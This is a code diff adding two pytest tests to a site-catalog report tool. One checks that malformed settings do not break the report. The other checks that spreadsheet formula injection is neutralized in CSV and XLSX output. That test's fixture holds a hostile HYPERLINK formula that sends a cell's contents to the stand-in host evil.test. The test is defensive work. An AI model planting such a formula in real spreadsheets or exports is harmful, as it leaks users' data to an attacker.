@@ -150,3 +150,32 @@ def test_disabled_keeps_previous_output(tmp_path):
         assert not any("site_match" in r for r in json.load(f)["sessions"])
     with open(p[".summary.json"]) as f:
         assert "site_names" not in json.load(f)
+
+
+def test_bad_sites_settings_do_not_fail_report(tmp_path):
+    sites_dir = tmp_path / "sites"
+    sites_dir.mkdir()
+    (sites_dir / "current.csv").write_bytes(make_catalog_csv(CATALOG_ROWS))
+    cfg = write_config(tmp_path / "config.ini", sites_dir, delimiter=";;",
+                       min_prefix_length="sixteen")
+    out, result = _run(tmp_path, cfg)
+    rows = _rows_by_user(_paths(out)[".json"])
+    assert {r["site_match"] for r in rows.values()} == {"catalog_unavailable"}
+    assert "bad_config" in result.stdout + result.stderr
+
+
+def test_formula_values_are_neutralized(tmp_path):
+    sites_dir = tmp_path / "sites"
+    sites_dir.mkdir()
+    evil = '=HYPERLINK("https://evil.test/?"&A2,"SEDE A")'
+    rows = [site_row(evil, "10.1.1.0/24", city="+ROMA")] + CATALOG_ROWS[1:]
+    (sites_dir / "current.csv").write_bytes(make_catalog_csv(rows))
+    out, _ = _run(tmp_path, write_config(tmp_path / "config.ini", sites_dir))
+    p = _paths(out)
+    with open(p[".csv"], encoding="utf-8-sig") as f:
+        text = f.read()
+    assert "'=HYPERLINK" in text and "'+ROMA" in text
+    ws = load_workbook(p[".xlsx"]).active
+    cells = [c for row in ws.iter_rows() for c in row if c.value == evil]
+    assert cells and all(c.data_type == "s" for c in cells)
+    assert _rows_by_user(p[".json"])["u1"]["site"] == evil
